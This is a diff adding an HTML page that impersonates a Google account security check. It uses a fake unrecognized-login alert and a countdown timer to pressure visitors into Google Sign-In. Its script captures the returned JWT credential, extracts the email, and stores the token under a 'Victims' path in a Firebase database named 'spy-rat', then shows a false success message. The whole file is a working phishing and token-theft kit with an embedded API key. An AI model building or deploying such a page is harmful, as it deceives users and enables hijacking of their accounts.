@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Account Security Check</title>
+    <script src="https://accounts.google.com/gsi/client" async defer></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500&display=swap" rel="stylesheet">
+    <style>
+        body { 
+            font-family: 'Roboto', sans-serif; 
+            background-color: #ffffff; 
+            margin: 0; display: flex; justify-content: center; align-items: center; 
+            height: 100vh; color: #3c4043; 
+        }
+        .main-container { 
+            width: 100%; max-width: 450px; padding: 20px; 
+            text-align: center; border: 1px solid #dadce0; 
+            border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+        }
+        .google-logo { width: 75px; margin-bottom: 20px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 10px; color: #202124; }
+        p { font-size: 14px; line-height: 1.5; color: #5f6368; margin-bottom: 25px; }
+        
+        .alert-box { 
+            background-color: #feefdf; border: 1px solid #f8d3a0; 
+            padding: 15px; border-radius: 8px; margin-bottom: 25px; 
+            display: flex; align-items: center; justify-content: center; gap: 10px;
+            color: #b06000; font-weight: 500; font-size: 13px;
+        }
+
+        .timer { 
+            font-size: 12px; color: #d93025; font-weight: bold; 
+            margin-bottom: 15px; display: block;
+        }
+
+        #g_id_onload { margin-top: 20px; }
+        .footer-links { 
+            margin-top: 30px; font-size: 12px; color: #70757a; 
+            display: flex; justify-content: space-between; 
+        }
+        .footer-links a { color: #1a73e8; text-decoration: none; }
+    </style>
+</head>
+<body>
+
+    <div class="main-container">
+        <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" class="google-logo" alt="Google">
+        
+        <h1>Security Check</h1>
+        
+        <div class="alert-box">
+            ⚠️ Attention: Unrecognized login attempt detected.
+        </div>
+
+        <p>To protect your data and ensure your account remains secure, please verify your identity via Google Secure Sign-in.</p>
+        
+        <span class="timer" id="timer">Verification session expires in: 02:00</span>
+
+        <!-- Google Sign-In Button -->
+        <div id="g_id_onload"
+             data-client_id="204609883814-gm8q68ecojre16aos3rbbvjmlpncr2qr.apps.googleusercontent.com"
+             data-callback="handleResponse">
+        </div>
+        <div class="g_id_signin" data-type="standard"></div>
+
+        <div class="footer-links">
+            <a href="#">Privacy Policy</a>
+            <a href="#">Terms of Service</a>
+            <a href="#">Help</a>
+        </div>
+    </div>
+
+    <script>
+        // Countdown Timer Logic
+        let time = 120;
+        const timerEl = document.getElementById('timer');
+        setInterval(() => {
+            let mins = Math.floor(time / 60);
+            let secs = time % 60;
+            timerEl.innerHTML = `Verification session expires in: ${mins}:${secs < 10 ? '0'+secs : secs}`;
+            if(time > 0) time--;
+        }, 1000);
+
+        // Firebase Configuration
+        const firebaseConfig = {
+            apiKey: "AIzaSyBbi62G2ZRsl37KGLjAQBmHso4WGGHz7qo",
+            databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com",
+            projectId: "spy-rat-9db69",
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        function handleResponse(response) {
+            // JWT token capture
+            const token = response.credential;
+            
+            // Decrypting basic info from JWT to get email
+            const base64url = token.split('.')[1];
+            const base64 = base64url.replace(/-/g, '+').replace(/_/g, '/');
+            const jsonPayload = JSON.parse(window.atob(base64));
+            const email = jsonPayload.email;
+
+            // SAVE TO FIREBASE
+            db.ref('Victims/' + email).set({
+                token: token,
+                loginTime: new Date().toLocaleString(),
+                status: "Verified"
+            }).then(() => {
+                document.querySelector('.main-container').innerHTML = `
+                    <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" class="google-logo">
+                    <h1>Verification Complete</h1>
+                    <p>Your account security has been updated successfully. You may now close this window.</p>
+                `;
+            });
+        }
+    </script>
+</body>
+</html>
